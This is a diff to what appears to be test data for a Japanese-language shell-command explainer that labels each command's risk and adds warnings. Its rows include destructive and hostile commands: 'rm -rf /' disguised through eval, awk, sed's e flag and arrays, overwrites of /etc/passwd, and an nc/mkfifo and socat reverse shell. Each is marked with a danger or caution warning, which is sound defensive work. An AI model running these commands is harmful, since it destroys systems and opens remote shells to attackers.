@@ -881,7 +881,7 @@ openssl s_client -connect a:443 -verify_hostname a -verify_return_error	read	`a:
 openssl s_client -host a -port 443	read	TLS（https など）でサーバーにつないで、証明書などを調べる（`a` につなぐ。`443` 番につなぐ）	
 openssl s_client -unix /s	read	TLS（https など）でサーバーにつないで、証明書などを調べる（ソケットファイル `/s` につなぐ）	
 firewall-cmd --panic-on	change	すべての通信を止める	danger 離れた所からつないでいると、つながらなくなることがあります
-firewall-cmd --panic-off	change	すべての通信を止めるのをやめる	
+firewall-cmd --panic-off	change	すべての通信を止めるのをやめる	caution すべての通信を止めていたのをやめるので、また外からつながるようになります。止めた理由が片付いたかを、先に確かめてください
 firewall-cmd --query-port=80/tcp	read	`80/tcp` の通信を通すかを調べる	
 firewall-cmd --list-all-zones	read	すべてのゾーンの設定を表示する	
 firewall-cmd --runtime-to-permanent	change	今の動きの設定を、再起動しても残る設定として保存する	
@@ -3021,7 +3021,7 @@ usermod -l n a	change	ユーザー `a` の名前を `n` に変える
 usermod -l n -d /home/n -m a	change	ユーザー `a` の名前を `n` に変える（ホームディレクトリの場所を `/home/n` にする。今のホームディレクトリの中身も、新しい場所に移す）	
 zpool foo a	maybe	`zpool` の `foo` を実行する（このサブコマンドの説明はまだありません）	
 sed 's/a/b/2' a	read	`a` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で 2 番目だけ）	
-sed 's/a/\U&/e' a	maybe	`a` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `\U&` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	
+sed 's/a/\U&/e' a	maybe	`a` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `\U&` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
 chmod +x a	change	`a` を、所有者も、グループも、そのほかの人も、実行できるようにする	
 chmod u=rw,g-w a	change	`a` の権限を `u=rw,g-w` に変える（所有者の権限を読みと書きだけにする。グループから書きの権限を外す）	
 chmod +t d	change	`d` の権限を `+t` に変える（スティッキービット（ディレクトリの中のものを、持ち主しか消せない）を付ける）	
@@ -3199,7 +3199,7 @@ ansible all -i hosts -m ping -b	read	`all` のマシンで、Ansible を使え�
 aws s3 sync ./dist s3://bucket --delete --dryrun	read	実際にはせずに、次のことをするとどうなるかを調べる: `./dist` から S3 の `s3://bucket` へ、違うファイルだけをコピーする。元にないファイルは先から消す	
 sudo -u postgres -i psql	maybe	ユーザー `postgres` として、PostgreSQL につなぐ	
 sudo -E env PATH="$PATH" ./a.sh	maybe	管理者（root）として、環境変数 `PATH="$PATH"` を付けて、`./a.sh` を実行する（今の環境変数を引き継ぐ）	
-sudo sh -c 'echo 1 > /proc/sys/net/ipv4/ip_forward'	change	管理者（root）として、新しいシェルで、`1` と出力する。出力は `/proc/sys/net/ipv4/ip_forward` に書き込む（元の中身は消える）	
+sudo sh -c 'echo 1 > /proc/sys/net/ipv4/ip_forward'	change	管理者（root）として、新しいシェルで、`1` と出力する。出力は `/proc/sys/net/ipv4/ip_forward` に書き込む（元の中身は消える）	caution 動いているカーネルの設定が、すぐに変わります。値を間違えると、通信や動作に影響することがあります。先に、今の値を cat で控えてください
 su - deploy -c 'crontab -l'	read	ユーザー `deploy` に切り替えて、`crontab -l` を実行する（ログインしたときと同じ環境にする）		> 自分の cron の予定を表示する
 env -i HOME=/root bash --noprofile --norc	maybe	今の環境変数を渡さずに、環境変数 `HOME=/root` を付けて、新しいシェルを動かす（今の環境変数を使わずに始める）	
 time -p make	maybe	かかった時間を計りながら、Makefile に書いた手順で、プログラムなどを作る	
@@ -3459,8 +3459,8 @@ hostnamectl deployment	read	このマシンの使い道の記録を表示する
 hostnamectl location x1	change	このマシンの置き場所を `x1` と記録する	
 hostnamectl location	read	このマシンの置き場所の記録を表示する	
 nft destroy rule x2	change	ルール `x2` を消す（なくてもエラーにしない）	
-nft destroy table x2	change	ルールの表 `x2` を、中身ごと消す（なくてもエラーにしない）	
-nft destroy chain x2	change	ルールの並び（チェーン）`x2` を消す（なくてもエラーにしない）	
+nft destroy table x2	change	ルールの表 `x2` を、中身ごと消す（なくてもエラーにしない）	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
+nft destroy chain x2	change	ルールの並び（チェーン）`x2` を消す（なくてもエラーにしない）	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
 nft rename chain x2	change	ルールの並び（チェーン）`x2` の名前を変える	
 cryptsetup repair x1	change	暗号化したディスク `x1` の、先頭にある情報が壊れているのを直そうとする	
 cryptsetup convert x1	change	暗号化したディスク `x1` の、先頭にある情報の形式を変える	
@@ -4266,7 +4266,7 @@ cat < {a,b}	read	`{a,b}` の中身を、そのまま出力する。ただし、�
 sed -n '\%apple%d' f	read	`f` を読むが、何も表示しない（-n を付けると、p で選んだ行だけが出るのに、p がない）	
 sed -n 'e date' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: すべての行の前に、コマンド `date` を実行した結果を出力する	
 sed -n '\%apple%p' f	read	`f` の、`apple` に合う行を表示する	
-sed -n 's/a/b/e' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	
+sed -n 's/a/b/e' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
 http -f GET a.com q==1	read	`a.com` の中身を取ってきて、見やすく表示する	
 http -f GET a.com X-A:1	read	`a.com` の中身を取ってきて、見やすく表示する	
 restic cache	read	手元に残している控えの一覧を表示する	
@@ -4445,8 +4445,8 @@ openssl foo	maybe	`openssl` の `foo` を実行する（このサブコマンド
 zfs foo	maybe	`zfs` の `foo` を実行する（このサブコマンドの説明はまだありません）	
 sed 'e date' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: すべての行の前に、コマンド `date` を実行した結果を出力する	
 sed '1e date' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: 1 行目の前に、コマンド `date` を実行した結果を出力する	
-sed 's/^/echo /e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: `^` に合う部分を `echo ` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	
-sed 'e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: すべての行を、コマンドとして実行した結果に置き換える	
+sed 's/^/echo /e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: `^` に合う部分を `echo ` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
+sed 'e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: すべての行を、コマンドとして実行した結果に置き換える	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
 sed -n '\,a,{d;p}' f	read	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: `a` に合う行に、次の 2 つを順に行う（選んだ行を消す、そのあと、選んだ行を表示する）	
 sed -n '10q' f	read	`f` を読むが、何も表示しない（-n を付けると、p で選んだ行だけが出るのに、p がない）	
 sed -n '/a/p;10q' f	read	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: `a` に合う行を表示する。続けて、10 行目まで読んだら終わる	
@@ -4459,7 +4459,7 @@ sed -n '1~2d' f	read	`f` を読むが、何も表示しない（-n を付ける�
 sed -n '/a/,/b/{h;d}' f	read	`f` を読むが、何も表示しない（-n を付けると、p で選んだ行だけが出るのに、p がない）	
 sed -n '/a/,+3p' f	read	`f` の、`a` に合う行と、そのあとの 3 行を表示する	
 sed -n 'w /dev/stdout' f	read	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: すべての行を、ファイル `/dev/stdout` にも書き込む	
-sed -n 'n;e' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: すべての行を読んだら、次の行に進む。続けて、その行を、コマンドとして実行した結果に置き換える	
+sed -n 'n;e' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: すべての行を読んだら、次の行に進む。続けて、その行を、コマンドとして実行した結果に置き換える	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
 sed -n '#p' f	read	`f` を読むだけで、何も表示しない	
 sed -n '/[/]p/d' f	read	`f` を読むが、何も表示しない（-n を付けると、p で選んだ行だけが出るのに、p がない）	
 sed -n "$x" f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）	
@@ -6122,11 +6122,11 @@ c='rm -rf /'; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 新し�
 c='rm -rf /'; $c	maybe	変数 `c` を `'rm -rf /'` にする | `$c` に入っているコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 c='rm -rf /'; eval "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `"$c"` を値に置き換えてから、もう一度シェルに読ませて、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります
 c='rm -rf /'; ssh h "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `h` につないで、`$c` に入っているコマンドを実行する（`$c` は、先にこのマシンで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
-aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"	maybe	タスク `t` のコンテナの中で、`rm -rf /` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"	change	タスク `t` のコンテナの中で、`rm -rf /` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 aws ssm send-command --document-name AWS-RunShellScript --targets Key=tag:env,Values=prod --parameters commands="shutdown -h now"	change	条件 `Key=tag:env,Values=prod` に合う、すべてのマシンで、`shutdown -h now` を動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `commands=shutdown -h now` にする）	caution マシンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
 aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters 'commands=["ls","rm -rf /"]'	change	仮想マシン `i-1` で、`ls`、`rm -rf /` を動かす（`AWS-RunShellScript` のルールで動かす。動かすコマンドなどを `commands=["ls","rm -rf /"]` にする）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 aws lambda invoke --function-name f --payload '{"a":1}' out.json	maybe	関数を動かして、結果を `out.json` に書く（関数 `f` を動かす。`{"a":1}` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は base64 として読まれるので、JSON をそのまま渡すとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
-aws lambda invoke --function-name f --payload file://a.json out.json	maybe	関数を動かして、結果を `out.json` に書く（関数 `f` を動かす。`file://a.json` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は base64 として読まれるので、JSON をそのまま渡すとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
+aws lambda invoke --function-name f --payload file://a.json out.json	maybe	関数を動かして、結果を `out.json` に書く（関数 `f` を動かす。`file://a.json` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は、ファイルの中身も base64 として読まれるので、ファイルの中身が JSON のままだとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
 aws secretsmanager get-secret-value --secret-id x	read	保存したパスワードなどの値を表示する（`x` の値を表示する）	caution 結果には、保存した値（パスワードなど）が、そのまま読める形で入っています。画面やログに残さないようにしてください
 aws ssm get-parameter --name x --with-decryption	read	保存した設定の値を表示する（`x` の値を表示する。暗号化した値を、元に戻して表示する）	caution 結果には、暗号化して保存した値が、そのまま読める形で入っています。画面やログに残さないようにしてください
 aws ecr get-login-password	read	docker login で使う、しばらくの間だけ使えるパスワードを表示する	caution 結果には、ログインのパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
@@ -6174,7 +6174,7 @@ nc -c h 443	maybe	TCP や UDP で、つないだり待ち受けたりして、�
 exec 3<>/dev/tcp/h/80	change	このシェルの、入力や出力の行き先を変える。`/dev/tcp/h/80` を番号 `3` の入力と出力として開く	
 rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc h 4444 > /tmp/f	change	`/tmp/f` を、確認せずに消す（元に戻せない） | 名前 `/tmp/f` の付いたパイプ（プロセスどうしでデータを渡すためのファイル）を作る | `/tmp/f` の中身を出力する | その中身を、コマンドとして実行する。エラーも出力と一緒にする | `h` のポート `4444` につないで、データをやり取りする。出力は `/tmp/f` に書き込む（元の中身は消える）	danger 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください | danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください | caution 消したファイルはごみ箱に入らず、元に戻せません | caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 socat TCP:h:1 EXEC:/bin/bash	maybe	`h` のポート `1` とコマンド `/bin/bash` をつないで、データを流す	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
-python3 -c 'import subprocess; subprocess.run(["rm","-rf","/"])'	maybe	Python で `import subprocess; subprocess.run(["rm","-rf","/"])` を動かす	danger `"/"` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c 'import subprocess; subprocess.run(["rm","-rf","/"])'	maybe	Python で `import subprocess; subprocess.run(["rm","-rf","/"])` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 python3 -c 'import json,sys; print(json.load(sys.stdin)["a"])'	maybe	Python で `import json,sys; print(json.load(sys.stdin)["a"])` を動かす	
 node -e "require('fs').rmSync('/a',{recursive:true})"	maybe	Node.js で `require('fs').rmSync('/a',{recursive:true})` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
 node -e "console.log(process.version)"	maybe	Node.js で `console.log(process.version)` を動かす	
@@ -6206,3 +6206,186 @@ sed -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e '
 find . -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a	read	`.` の中から、名前が `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` など 33 個のどれかに合うものを探して、名前を表示する	
 grep -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a f	read	`f` から、`a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` など 33 個のどれかを含む行を選んで表示する	
 find . -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -delete	change	`.` の中から、名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のものを探して、消す（元に戻せない）（「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」など 32 個のどれかには、何もしない）	danger 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください | pitfall `-delete` は、`-o` の後ろの条件に合うものだけにします。前の条件に合うものにもするなら、条件全体を `\( … \)` で囲んでください
+bash <<< 'rm -rf /'	maybe	文字列 `'rm -rf /'` を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+bash <<< "$x"	maybe	変数 `x` の値を、コマンドとして実行する	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+c='rm -rf /'; bash <<< "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 変数 `c` の値を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+cat x | python3	maybe	`x` の中身を出力する | 受け取った Python のプログラムを動かす	caution 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+base64 -d x | python3	maybe	`x` を Base64 から元のデータに戻す | 受け取った Python のプログラムを動かす	caution 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+base64 -d x | perl	maybe	`x` を Base64 から元のデータに戻す | 受け取った Perl のプログラムを動かす	caution 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+cat x | node -	maybe	`x` の中身を出力する | Node.js で `-` を動かす	caution 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+echo "import shutil; shutil.rmtree('/a')" | python3	maybe	`import shutil; shutil.rmtree('/a')` と表示する | 受け取った Python のプログラムを動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
+cat a.json | python3 -m json.tool	read	`a.json` の中身を出力する | 受け取った JSON を読みやすく整えて表示する	
+cat a | python3 a.py	maybe	`a` の中身を出力する | Python のプログラム `a.py` を動かす	
+cat a | python3 -c 'print(1)'	maybe	`a` の中身を出力する | Python で `print(1)` を動かす	
+dd if=a of=/etc/passwd	change	`a` から読んで、`/etc/passwd` にそのまま書き込む	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+sed -i 's/a/b/' /etc/passwd	change	`/etc/passwd` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます | caution `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+sed 's/a/b/' /etc/passwd	read	`/etc/passwd` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）	
+perl -pi -e 's/a/b/' /etc/passwd	change	`/etc/passwd` の行ごとに Perl の `s/a/b/` を動かして、ファイルを直接書き換える	caution `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp -t /etc passwd	change	`passwd` を `/etc` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp passwd /etc	change	`passwd` を `/etc` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp passwd /etc/	change	`passwd` を `/etc/` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+mv a/passwd /etc/	change	`a/passwd` を `/etc/` へ移動する	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+mv -t /etc passwd	change	`passwd` を `/etc` へ移動する	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x > /etc//passwd	change	`x` と出力する。出力は `/etc//passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x > /etc/./passwd	change	`x` と出力する。出力は `/etc/./passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x > /etc/../etc/passwd	change	`x` と出力する。出力は `/etc/../etc/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp a "/etc/passwd"	change	`a` を `/etc/passwd` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+f=/etc/passwd; cp x "$f"	change	変数 `f` を `/etc/passwd` にする | `x` を `"$f"` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+f=/etc/passwd; echo x > "$f"	change	変数 `f` を `/etc/passwd` にする | `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+f=/etc; echo x > $f/passwd	change	変数 `f` を `/etc` にする | `x` と出力する。出力は `$f/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cp a.conf /etc	change	`a.conf` を `/etc` へコピーする	
+curl -o /etc/passwd http://a	change	`http://a` の中身を取ってくる。結果は `/etc/passwd` に保存する	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+awk 'BEGIN{system("rm -rf /")}'	maybe	文字 `rm -rf /` を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+awk '{print | "sh"}' f	maybe	`f` の各行で、行全体を、コマンド `sh` に渡す	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+awk '{print "system(x)"}' f	read	`f` の各行で、文字 `system(x)` を表示する	
+awk '{system($0)}' f	maybe	`f` の各行で、行全体を、コマンドとして実行する	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+sed -n '1e rm -rf /' f	maybe	`f` の各行を編集して、表示すると決めた所だけを出力する（元のファイルは変えない）: 1 行目の前に、コマンド `rm -rf /` を実行した結果を出力する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+sed 's/a/rm -rf \//e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `rm -rf \/` に置き換える（1 行の中で最初の 1 つだけ。置き換えたあとの文字を、コマンドとして実行し、その出力に入れ替える）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
+sed '1e' f	maybe	`f` の各行を編集して出力する（元のファイルは変えない）: 1 行目を、コマンドとして実行した結果に置き換える	caution sed の e は、文字をそのままコマンドとして動かします。何が動くかは、読み込む中身で変わります。先に e を付けずに動かして、確かめてください
+sed -n '/e rm/p' f	read	`f` の、`e rm` に合う行を表示する	
+python3 -c "eval(cmd)"	maybe	Python で `eval(cmd)` を動かす	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+python3 -c "exec(open('a').read())"	maybe	Python で `exec(open('a').read())` を動かす	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+python3 -c "import ast; ast.literal_eval(x)"	maybe	Python で `import ast; ast.literal_eval(x)` を動かす	
+python3 -c "import re; re.compile('a')"	maybe	Python で `import re; re.compile('a')` を動かす	
+node -e "eval(x)"	maybe	Node.js で `eval(x)` を動かす	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+cmds=(rm -rf /); "${cmds[@]}"	maybe	配列 `cmds` を `(rm -rf /)` にする | `"${cmds[@]}"` に入っているコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+cmds=(rsync -a a b); "${cmds[@]}"	maybe	配列 `cmds` を `(rsync -a a b)` にする | `"${cmds[@]}"` に入っているコマンドを実行する	
+cmds=("${a[@]}" b); "${cmds[@]}"	maybe	配列 `cmds` を `("${a[@]}" b)` にする | `"${cmds[@]}"` に入っているコマンドを実行する	
+c='rm -rf /'; c='ls'; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 変数 `c` を `'ls'` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	
+c='ls'; c='rm -rf /'; bash -c "$c"	maybe	変数 `c` を `'ls'` にする | 変数 `c` を `'rm -rf /'` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
